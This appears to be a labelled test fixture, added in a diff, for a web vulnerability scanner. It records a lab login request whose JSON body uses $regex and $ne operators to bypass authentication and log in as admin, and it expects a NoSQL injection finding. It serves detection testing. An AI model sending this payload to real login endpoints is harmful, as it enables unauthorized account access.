@@ -1,0 +1,30 @@
+{
+  "id": "NOSQLI-V001",
+  "family": "nosql_injection",
+  "label": "vulnerable",
+  "reference": "PortSwigger lab: Exploiting NoSQL operator injection to bypass authentication",
+  "description": "JSON login with $regex username and $ne password logs in as admin",
+  "transaction": {
+    "request": {
+      "method": "POST",
+      "url": "http://lab.local/login",
+      "headers": {
+        "Host": "lab.local",
+        "Content-Type": "application/json"
+      },
+      "body": "{\"username\": {\"$regex\": \"admin.*\"}, \"password\": {\"$ne\": \"\"}}",
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 302,
+      "headers": {
+        "Location": "/my-account?id=adminx9k2",
+        "Set-Cookie": "session=dummy1"
+      },
+      "body": null
+    }
+  },
+  "expected": [
+    "NoSQL Injection (possible authentication bypass)"
+  ]
+}
